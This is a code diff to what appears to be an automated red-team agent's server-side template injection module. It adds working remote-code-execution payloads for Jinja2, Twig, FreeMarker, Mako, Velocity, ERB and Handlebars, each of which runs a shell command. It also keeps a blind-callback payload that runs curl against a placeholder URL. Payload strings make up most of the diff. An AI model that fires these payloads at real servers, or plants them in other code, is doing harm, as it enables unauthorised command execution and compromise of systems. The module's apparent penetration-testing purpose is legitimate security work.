@@ -11,6 +11,7 @@ from __future__ import annotations
 from agents.red_team.specialist_base import (
     SpecialistAgent, AttackContext, SpecialistResult, Payload
 )
+from engine.exploit_taxonomy import get_all_payloads
 
 
 class SSTISpecialist(SpecialistAgent):
@@ -19,19 +20,17 @@ class SSTISpecialist(SpecialistAgent):
     ATTACK_CLASS = 'template_injection'
 
     AVAILABLE_ACTIONS = [
-        'math_probe',          # {{7*7}} -> 49 confirms SSTI
-        'class_traversal',     # __class__.__mro__[2].__subclasses__()
-        'config_leak',         # {{config}} or {{settings}}
-        'import_probe',        # {{''.__class__.__mro__[2].__subclasses__()[X]}}
-        'os_popen',            # os.popen('id').read()
-        'subprocess_call',     # subprocess.Popen(['id'])
-        'request_object',      # {{request.application.__globals__}}
-        'self_object',         # {{self._TemplateReference__context}}
-        'eval_injection',      # {{''|attr('__class__')}}
-        'blind_callback',      # trigger OOB callback to confirm
+        'math_probe', 'class_traversal', 'config_leak',
+        'import_probe', 'os_popen', 'subprocess_call',
+        'request_object', 'self_object', 'eval_injection',
+        'blind_callback',
+        # Extended from taxonomy — multi-engine support
+        'twig_rce', 'freemarker_rce', 'mako_rce',
+        'velocity_rce', 'erb_rce', 'handlebars_rce',
+        'jinja2_cycler', 'jinja2_request',
     ]
 
-    SEED_PAYLOADS = [
+    SEED_PAYLOADS = get_all_payloads('ssti')[:30] or [
         '{{7*7}}', '${7*7}', '#{7*7}', '<%= 7*7 %>',
         '{{config}}', '{{self}}', '{{request}}',
         "{{''.__class__.__mro__[2].__subclasses__()}}",
@@ -48,6 +47,15 @@ class SSTISpecialist(SpecialistAgent):
         'self_object': "{{self._TemplateReference__context.cycler.__init__.__globals__.os.popen('id').read()}}",
         'eval_injection': "{%for x in ''.__class__.__mro__[2].__subclasses__()%}{%if 'warning'in x.__name__%}{{x()._module.__builtins__['__import__']('os').popen('id').read()}}{%endif%}{%endfor%}",
         'blind_callback': "{{''.__class__.__mro__[2].__subclasses__()[IDX]('curl CALLBACK_URL',shell=True)}}",
+        # Multi-engine payloads from taxonomy
+        'twig_rce': "{{_self.env.registerUndefinedFilterCallback('system')}}{{_self.env.getFilter('id')}}",
+        'freemarker_rce': '<#assign ex="freemarker.template.utility.Execute"?new()>${ex("id")}',
+        'mako_rce': "${__import__('os').popen('id').read()}",
+        'velocity_rce': '#set($x="")##$x.class.forName("java.lang.Runtime").getRuntime().exec("id")',
+        'erb_rce': '<%= system("id") %>',
+        'handlebars_rce': '{{#with "s" as |string|}}{{#with "e"}}{{#with split as |conslist|}}{{this.pop}}{{this.push (lookup string.sub "constructor")}}{{this.pop}}{{#with string.split as |codelist|}}{{this.pop}}{{this.push "return require(\'child_process\').execSync(\'id\')"}}{{this.pop}}{{#each conslist}}{{#with (string.sub.apply 0 codelist)}}{{this}}{{/with}}{{/each}}{{/with}}{{/with}}{{/with}}{{/with}}',
+        'jinja2_cycler': "{{cycler.__init__.__globals__.os.popen('id').read()}}",
+        'jinja2_request': "{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}",
     }
 
     def get_specialist_state_key(self, ctx: AttackContext) -> str:
